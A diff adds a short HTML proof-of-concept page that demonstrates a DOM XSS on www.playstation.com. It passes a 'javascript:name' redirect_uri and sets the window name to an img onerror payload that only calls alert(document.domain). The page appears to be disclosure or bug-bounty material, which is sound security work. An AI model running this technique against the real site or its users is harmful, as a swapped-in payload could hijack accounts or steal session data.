@@ -1,0 +1,13 @@
+<meta name="robots" content="noindex, nofollow">
+<!doctype html><meta charset=utf-8><title>Beta link demo</title>
+<h1>Security test: PlayStation beta-program redirect_uri</h1>
+<p>Demonstrates a DOM XSS in www.playstation.com with the researcher's own test account. Origin of this page: <b id=o></b></p>
+<p><button id=x style="font-size:22px">1. Open beta program (script payload)</button></p>
+<p><button id=c style="font-size:22px">2. Control: redirect_uri=https://www.playstation.com/</button></p>
+<script>
+o.textContent=location.origin;
+var b='https://www.playstation.com/en-us/beta-program-at-playstation/?emplink=1&uuid=q7zk&redirect_uri=';
+var p='<img src=x onerror=alert(document.domain)>';
+x.onclick=function(){window.open(b+'javascript:name',p)};
+c.onclick=function(){window.open(b+encodeURIComponent('https://www.playstation.com/'),p+' ')};
+</script>
